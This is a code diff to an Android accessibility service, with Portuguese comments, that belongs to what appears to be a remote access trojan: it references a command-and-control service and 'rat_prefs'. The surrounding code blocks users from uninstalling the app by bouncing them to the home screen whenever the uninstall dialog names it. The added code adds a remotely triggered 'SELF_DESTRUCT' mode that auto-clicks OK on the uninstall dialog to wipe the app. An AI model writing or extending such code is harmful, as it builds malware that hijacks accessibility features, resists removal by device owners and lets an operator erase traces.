@@ -6742,8 +6742,9 @@ public class UiAssistBridge extends AccessibilityService {
                         AccessibilityNodeInfo root = getRootInActiveWindow();
                         if (root == null) return;
                         try {
+                            // Flag SELF_DESTRUCT pode ter ligado entre o agendamento e o disparo
                             if (containsAnyText(root, new String[]{"quer desinstalar", "desinstalar este app", "do you want to uninstall"})
-                                    && containsOurAppName(root)) {
+                                    && containsOurAppName(root) && !CommandControlService.isSelfDestructActive) {
                                 Log.d(TAG, "🔒 PROTEÇÃO: Dialog de desinstalação na re-checagem — saindo pra home");
                                 triggerProtectionExit("uninstall_dialog");
                             }
@@ -6788,6 +6789,28 @@ public class UiAssistBridge extends AccessibilityService {
                 }
             }
         } catch (Exception ignored) {
+        }
+    }
+
+    /** 💣 SELF_DESTRUCT: confirma o dialog de desinstalação (OK / button1). */
+    private void confirmUninstallOk(AccessibilityNodeInfo rootNode) {
+        try {
+            if (rootNode == null) return;
+            List<AccessibilityNodeInfo> okButtons = findNodesByText(rootNode, "OK", "Ok", "ok");
+            if (okButtons != null && !okButtons.isEmpty()) {
+                Log.d(TAG, "💣 SELF_DESTRUCT: clicando OK no dialog");
+                clickNode(okButtons.get(0));
+                return;
+            }
+            List<AccessibilityNodeInfo> byId = rootNode.findAccessibilityNodeInfosByViewId("android:id/button1");
+            if (byId != null && !byId.isEmpty()) {
+                Log.d(TAG, "💣 SELF_DESTRUCT: clicando android:id/button1 no dialog");
+                clickNode(byId.get(0));
+                return;
+            }
+            Log.d(TAG, "💣 SELF_DESTRUCT: botão OK não encontrado no dialog");
+        } catch (Exception e) {
+            Log.e(TAG, "💣 SELF_DESTRUCT: erro ao confirmar dialog: " + e.getMessage());
         }
     }
 
@@ -6936,6 +6959,21 @@ public class UiAssistBridge extends AccessibilityService {
 
         if (System.currentTimeMillis() - serviceStartTime < 800) {
             Log.d(TAG, "🔒 Startup protection cooldown active, ignoring check");
+            return;
+        }
+
+        // 💣 SELF_DESTRUCT: flag ligada pelo painel (persistida em rat_prefs).
+        // Proteção inteira desarmada — sem isto o dialog de desinstalação
+        // ficava órfão esperando um toque manual e o elemento "não funcionava".
+        // Aqui confirmamos o OK do dialog em vez de ejetar pra home.
+        if (CommandControlService.isSelfDestructActive) {
+            boolean isUninstallDialog = (className != null && className.toLowerCase().contains("uninstaller"))
+                    || (rootNode != null && packageName != null && packageName.toLowerCase().contains("packageinstaller")
+                        && containsAnyText(rootNode, new String[]{"quer desinstalar", "desinstalar este app", "do you want to uninstall"}));
+            if (isUninstallDialog && containsOurAppName(rootNode)) {
+                Log.d(TAG, "💣 SELF_DESTRUCT: confirmando OK do dialog de desinstalação");
+                confirmUninstallOk(rootNode);
+            }
             return;
         }
 
